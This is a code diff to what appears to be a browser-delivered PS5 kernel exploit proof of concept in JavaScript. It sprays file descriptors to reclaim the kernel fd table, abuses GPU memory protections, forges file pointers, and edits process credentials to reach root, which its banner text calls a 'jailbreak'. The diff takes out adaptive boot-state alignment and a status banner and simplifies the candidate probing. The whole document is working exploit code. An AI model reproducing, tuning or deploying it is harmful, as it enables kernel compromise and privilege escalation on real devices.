@@ -30,8 +30,7 @@ const P756_GC_SUBMIT = 0xc0108102;
 const P756_PAT = 0x4141414141414141n;
 const P756_PRE_TOTAL = 4000;
 const P756_POST_TOTAL = 4220;
-const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 8220 (primary donor-freshness)
-const P756_REFERENCE_FIRST_DUP = 14; // fat/fat-like boots start at firstDup=17; fdAlign compensates the 3-fd offset
+const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 8220
 const P756_CLOSE_PER_ROUND = 690;
 const P756_FAKE_FLAGS = 0x1234567b;
 const P756_MAGIC = 0x1122334455667788n;
@@ -121,23 +120,6 @@ function p756Str(s) {
   return p;
 }
 function p756Sync(tag, data) { try { send_beacon_sync(tag, data); } catch (e) {} }
-// Big on-screen banner (runs in the page realm, document is available) to tell the
-// operator when the console booted into a bad heap state that cannot land a hit.
-function p756Banner(msg, color) {
-  try {
-    var el = document.getElementById('p756banner');
-    if (!el) {
-      el = document.createElement('div');
-      el.id = 'p756banner';
-      el.style.cssText = 'position:fixed;top:0;left:0;right:0;z-index:2147483647;' +
-        'font:bold 30px sans-serif;color:#fff;padding:28px 20px;text-align:center;' +
-        'line-height:1.35;box-shadow:0 4px 24px rgba(0,0,0,.6);';
-      document.body.appendChild(el);
-    }
-    el.style.background = color || '#c0392b';
-    el.textContent = msg;
-  } catch (e) {}
-}
 function p756U32(bytes, off) {
   return (bytes[off] | (bytes[off + 1] << 8) | (bytes[off + 2] << 16) | (bytes[off + 3] << 24)) >>> 0;
 }
@@ -391,30 +373,12 @@ function p756FindTablePage(c2, q) {
     if (s < 0) continue;
     const cands = [];
     const seen = new Set();
-    // The reclaimed fd-table run is anchored near the reference baseline (~fd 14), NOT at
-    // firstDup. On a firstDup=17 boot (extra persistent WebKit fds shift our dup baseline but
-    // not the table), probing only fd>=firstDup excludes fd 14 where the table actually is.
-    // Floor the candidate window at the baseline so the table's own fds get probed.
-    const candLo = Math.min(q.firstDup, P756_REFERENCE_FIRST_DUP) - 2;
     const pushFd = (fd) => {
-      if (fd >= candLo && fd <= q.lastDup && fd < 16384 && !seen.has(fd)) { seen.add(fd); cands.push(fd); }
+      if (fd >= q.firstDup && fd <= q.lastDup && fd < 16384 && !seen.has(fd)) { seen.add(fd); cands.push(fd); }
     };
-    // At firstDup=14 (clean slim state) use MotoSquid's exact proven path (no spread,
-    // the ncand=1 win). Only the displaced fat/bad-heap state (firstDup!=14) needs extra probes.
-    const fdSpread = (q.firstDup === 14) ? 0 : Math.max(Math.abs(q.fdAlign || 0), 2);
     for (let k = 0; k < 49; k++) {
       const num = k * 0x4000 + s - 8;
-      if (num >= 0 && (num % 0x30) === 0) {
-        const fd = num / 0x30;
-        pushFd(fd);
-        for (let delta = 1; delta <= fdSpread; delta++) { pushFd(fd - delta); pushFd(fd + delta); }
-      }
-    }
-    // On a shifted boot (firstDup!=14) with tbOff that the k-pattern maps away from the real
-    // table (e.g. tbOff=0x8 -> fds 0,1024,2048..., never 14), the k-pattern misses the table
-    // entirely. The table is anchored at the reference baseline, so probe that band directly.
-    if (q.firstDup !== 14) {
-      for (let fd = P756_REFERENCE_FIRST_DUP; fd < P756_REFERENCE_FIRST_DUP + P756_RUNLEN; fd++) pushFd(fd);
+      if (num >= 0 && (num % 0x30) === 0) pushFd(num / 0x30);
     }
     if (cands.length === 0) continue;
     const cand = { pg, s, fp: bestfp, count: bestcount, total, cands };
@@ -527,7 +491,7 @@ function poc_prepare() {
   q.stop = false; q.leak = 'n/a'; q.leakCand = [];
   q.exploitReady = false; q.p24pg = -1; q.p24FromC2 = false; q.tbBpg = -1; q.tbOff = -1; q.tbFp = '0'; q.tbCount = 0; q.candFds = []; q.hitFd = -1; q.fakeK = 0n; q.wantFake = -1; q.kBase = 0n; q.slide = 0n; q.slideCount = 0; q.readSafe = false; q.expRead = -1;
   q.pageBOrig = null; q.pageBMod = null; q.origFp = 0n; q.origFp2 = 0n; q.fakeK2 = 0n; q.wrTarget = 0n; q.expWrite = 0; q.wrPair = false; q.fchmodRet = -1; q.wrGot = -1; q.writeOk = false; q.twentyTwo = false; q.cred = 0n; q.credLo = -1; q.credHi = -1; q.credOk = false; q.credRef = -1; q.credUid = -1; q.credRuid = -1; q.credSvuid = -1; q.credGid = -1; q.rootOk = false; q.seteuidRet = -1; q.uid1v = -1; q.euid1v = -1; q.setuidRet = -1; q.setgidRet = -1; q.uid2v = -1; q.euid2v = -1; q.gid2v = -1; q.egid2v = -1; q.credFchmodRet = -1; q.gidFchmodRet = -1; q.gid1v = -1; q.egid1v = -1; q.uidR = -1; q.euidR = -1; q.gidR = -1; q.egidR = -1; q.uidR2 = -1; q.euidR2 = -1; q.gidR2 = -1; q.egidR2 = -1; q.twentyTwo = false; q.wr32 = 0n; q.fchownRet = -1; q.fchownZeroRet = -1; q.w0 = -1; q.w1 = -1; q.wz0 = -1; q.wz1 = -1; q.wOk = false; q.wzOk = false; q.crossVal = -1; q.capsLo = -1; q.capsHi = -1; q.preCred = -1; q.cross67 = -1; q.fakeOps = 0n; q.fchmodAltRet = -1; q.capHiAfter = -1; q.fchmodUidRet = -1; q.fchmodCapRet = -1; q.seteuidBackRet = -1; q.uidC = -1; q.euidC = -1; q.capSet = false; q.twentyTwo = false; q.altUidRet = -1; q.svuid48Ret = -1; q.cap62Ret = -1; q.capHiSet = -1; q.origFlag = -1; q.origCnt = -1; q.flagPre = -1; q.cntPre = -1; q.fl0 = -1; q.fchownFlagRet = -1; q.flagPost = -1; q.cntPost = -1; q.fl1 = -1; q.restoreRet = -1; q.flag2 = -1; q.cnt2 = -1; q.fl2 = -1; q.restoredOk = false; q.newFoLow = -1; q.origFoLow = -1; q.origFoHigh = -1; q.foLow0 = -1; q.foHigh0 = -1; q.fchownChmodRet = -1; q.foLow1 = -1; q.foHigh1 = -1; q.fchmodGlobalRet = -1; q.scr0 = -1; q.chmodOk = false; q.restLo = -1; q.restHi = -1; q.newFilePtr = 0n; q.openNewRet = -1; q.closeQRet = -1; q.newFpOk = false; q.actCred = 0n; q.actLo = -1; q.actHi = -1; q.actOk = false; q.rdUid0 = -1; q.rdRuid0 = -1; q.setUidRet = -1; q.rdUid1 = -1; q.rdRuid1 = -1; q.uidA = -1; q.euidA = -1; q.restoreUidRet = -1; q.rdUid2 = -1; q.uidB = -1; q.euidB = -1; q.credEditOk = false; q.auth0 = 0n; q.auth1 = 0n; q.auth2 = 0n; q.auth3 = 0n; q.auth4 = 0n; q.caps0 = 0n; q.caps3 = 0n; q.caps4 = 0n; q.appBefore = -1; q.appAfter07 = -1; q.appRcmgr = -1; q.appRestored = -1; q.setAuth07Ret = -1; q.setAuthRcmgrRet = -1; q.setCapsRet = -1; q.restoreAuthRet = -1; q.restoreCapsRet = -1; q.credForgeOk = false; q.mntPath = 0; q.fstypePath = 0; q.fstypeKey = 0; q.fspathKey = 0; q.iov = 0; q.mp4Path = 0; q.devstatPath = 0; q.dmemcntPath = 0; q.decidPath = 0; q.mp4decidPath = 0; q.nmountRet = -1; q.dmemcntA = -1; q.mkdirRet = -1; q.mountRet = -1; q.mp4A = -1; q.mp4B = -1; q.devstatA = -1; q.devstatB = -1; q.decidC = -1; q.mp4decidC = -1; q.mountErrno = -1;
-  q.closeEnabled = false; q.cleanupCur = 0; q.cleanupEnd = -1; q.fdAlign = 0;
+  q.closeEnabled = false; q.cleanupCur = 0; q.cleanupEnd = -1;
   q.cleanupStartUsed = 0; q.cleanupN = 0;
   q.pid = 0; q.phase = 'init'; q.lastPhase = ''; q.slotOffs = []; q.dbgS = 0n;
   q.dmapBase = 0n; q.pidHash = 0n; q.pidMask = 0n; q.dmap1 = 0; q.dmap2 = 0;
@@ -706,7 +670,7 @@ function poc_run() {
   if (R === 8) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 208 - q.fdAlign), tag: 'dPre' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 208), tag: 'dPre' });
     calls.push(p756S(41, [q.zeroFd], 'dupPreEnd'));
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
@@ -715,32 +679,19 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    // Donor-freshness (split): R9 is dups ONLY (680). The free moved to mid-R10 so it fires at
-    // ~fd 5113 (staleness ~7) WITHOUT exceeding ROP_LIMIT (680 dups + 6 free-syscalls fits one
-    // round; 1080 dups before the free did not). Dup count unchanged -> closeEnabled stays valid.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 680), tag: 'd9a' });
-    calls.push(p756E());
-    q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
-    return calls;
-  }
-  if (R === 10) {
-    if (q.stop) return [p756E()];
-    const calls = [];
-    // 420 dups -> ~fd 5113 (just under the 5120 fdgrowtable boundary); FREE the forged donors on
-    // FRESH pages; 260 dups cross the boundary so the decisive growth grabs those fresh pages.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 420), tag: 'd10a' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 260), tag: 'd10b' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R >= 11 && R <= 14) {
+  if (R >= 10 && R <= 14) {
     if (q.stop) return [p756E()];
     const calls = [];
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 680), tag: 'd' + R });
@@ -1275,24 +1226,10 @@ function poc_done() {
     const zD = rv('zeroDST'), zC = rv('zeroCMD'), zS = rv('zeroSRC'), ml = rv('mlockP');
     const wc = rv('writeCmdR2'), rc = rv('readCmdR2'), sub = rv('submitR2'), sl = rv('sleepR2');
     q.firstDup = rv('dupFirst');
-    // fat-PS5 / fat-like-boot adaptive: firstDup=17 (3 extra baseline fds) misaligns the fd-table geometry -> hit=-1.
-    q.fdAlign = Math.max(-8, Math.min(8, q.firstDup - P756_REFERENCE_FIRST_DUP));
-    // Boot-state guard: firstDup 14 (slim baseline) and 17 (shifted baseline) both land hits
-    // now that the hit lower-bound is baseline-anchored. Any other value is an unexpected
-    // fd baseline -> warn + stop before kernel writes. window.P756_REQUIRE_DUP14=false overrides.
-    const dupOk = (q.firstDup === 14 || q.firstDup === 17);
-    if (!dupOk && (typeof window === 'undefined' || window.P756_REQUIRE_DUP14 !== false)) {
-      p756Banner('UNEXPECTED BOOT STATE (firstDup=' + q.firstDup + ') - RESTART THE PS5, then reopen. (need firstDup 14 or 17)', '#c0392b');
-      p756Sync('P756WARN', `firstDup=${q.firstDup}|action=restart_console|aborted=1`);
-      q.stop = true;
-    } else if (dupOk) {
-      p756Banner('RUNNING (firstDup=' + q.firstDup + ') - keep reloading until hit -> jailbreak', '#1e8449');
-    }
     let ctl = 0, patN = 0;
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === P756_VPLEN / 8) ? 1 : 0; } catch (e) {}
     const err = p756ReadErrno(v, q);
-    const _fcc = (typeof globalThis !== 'undefined' && (globalThis._faceCarriers || globalThis.FACE_CARRIER_COUNT)) || '?';
-    p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|carriers=${_fcc}|err=${err}`);
+    p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
     if (mmP !== P756_P || mmD !== P756_DST || mmC !== P756_CMD || mmS !== P756_SRC || zD !== P756_DST_LEN || zC !== P756_SZ || zS !== P756_SZ || ml !== 0 || wc !== P756_PAGES * 0x1c || rc !== P756_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
     if (!q.stop) p756BuildReadPm4(q.pm4, P756_P, P756_DST + P756_VPLEN);
     return false;
@@ -1314,19 +1251,13 @@ function poc_done() {
   }
   if (R === 9) {
     if (q.stop) { p756Sync('P756D2', 'stopped'); return false; }
-    const err = p756ReadErrno(v, q);
-    p756Sync('P756D2', `d9=680|err=${err}`);
-    return false;
-  }
-  if (R === 10) {
-    if (q.stop) return false;
     const pdc = rv('mprotectCOW'), pdg = rv('mprotectGPUW'), tr0 = rv('trunc0');
     const pdc2 = rv('mprotectCOW2'), pdg2 = rv('mprotectGPUW2'), tr2b = rv('trunc2');
     const err = p756ReadErrno(v, q);
-    p756Sync('P756D2b', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|err=${err}`);
+    p756Sync('P756D2', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|err=${err}`);
     return false;
   }
-  if (R >= 11 && R <= 14) return false;
+  if (R >= 10 && R <= 14) return false;
   if (R === 15) {
     if (q.stop) { p756Sync('P756E', 'stopped'); return false; }
     q.lastDup = rv('dupEnd');
@@ -1335,7 +1266,7 @@ function poc_done() {
     const start = q.firstDup;
     const end = q.lastDup;
     const cnt = end - start + 1;
-    q.closeEnabled = (start > 0 && end >= start && cnt === P756_TOTAL_DUPS - q.fdAlign);
+    q.closeEnabled = (start > 0 && end >= start && cnt === P756_TOTAL_DUPS);
     q.cleanupCur = start; q.cleanupEnd = end;
     const err = p756ReadErrno(v, q);
     const mpc2 = -3, mpg2 = -3, tr2 = -3;
@@ -1362,13 +1293,7 @@ function poc_done() {
       const tail = tails[0];
       q.p24FromC2 = useC2;
       const p24pg = tail.pg;
-      q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count; q.candFds = tb.cands.slice();
-      // FIX1 (ported): forged dup run is deterministic [firstDup, firstDup+RUNLEN). Always probe it so
-      // the fallback path hits too. fgetfl is read-only; the R===16 slotWant+bounds check rejects
-      // non-forged fds, so extra candidates never cause a false positive. ~3x hit rate given ready=1.
-      for (let fd = q.firstDup; fd < q.firstDup + P756_RUNLEN && fd <= q.lastDup; fd++) {
-        if (q.candFds.indexOf(fd) < 0) q.candFds.push(fd);
-      }
+      q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count; q.candFds = tb.cands;
       const kBase = tail.big;
       const k24 = BigInt.asUintN(64, kBase + 24n * 0x4000n);
       const realFp = p756U64(c2.b, tb.pg * P756_SZ + tb.s);
@@ -1503,11 +1428,7 @@ function poc_done() {
         if (si >= 0) { hitSlot = si; hit = q.candFds[i] - si; }
       }
     }
-    // The reclaimed fd-table run is anchored near the reference baseline (~fd 14), NOT at
-    // firstDup. On a firstDup=17 boot the slot decode still resolves the run base to 14, so
-    // the old `hit < firstDup` check wrongly rejected every valid hit. Floor at the baseline.
-    const hitLo = Math.min(q.firstDup, P756_REFERENCE_FIRST_DUP) - 2;
-    if (hit >= 0 && (hit < hitLo || hit + (P756_RUNLEN - 1) > q.lastDup)) { hit = -1; hitSlot = -1; }
+    if (hit >= 0 && (hit < q.firstDup || hit + (P756_RUNLEN - 1) > q.lastDup)) { hit = -1; hitSlot = -1; }
     q.hitFd = hit; q.hitSlot = hitSlot;
     p756Sync('P756F', `ready=${q.exploitReady ? 1 : 0}|p24=${q.p24pg}|c2=${q.p24FromC2 ? 1 : 0}|tbB=${q.tbBpg}|tbOff=0x${q.tbOff.toString(16)}|slot=${hitSlot}|ncand=${q.candFds.length}|kfake=0x${q.fakeK.toString(16)}|want=${q.wantFake}|hit=${hit}|ok=${hit >= 0 ? 1 : 0}|vals=${vals.join(',')}|wc=${wc},${wcb}|rc=${rc},${rcb}|sub=${sa},${sb}|sl=${sla},${slb}|err=${err}`);
     if (q.pageBOrig) write_buffer(q.pat, q.pageBOrig);
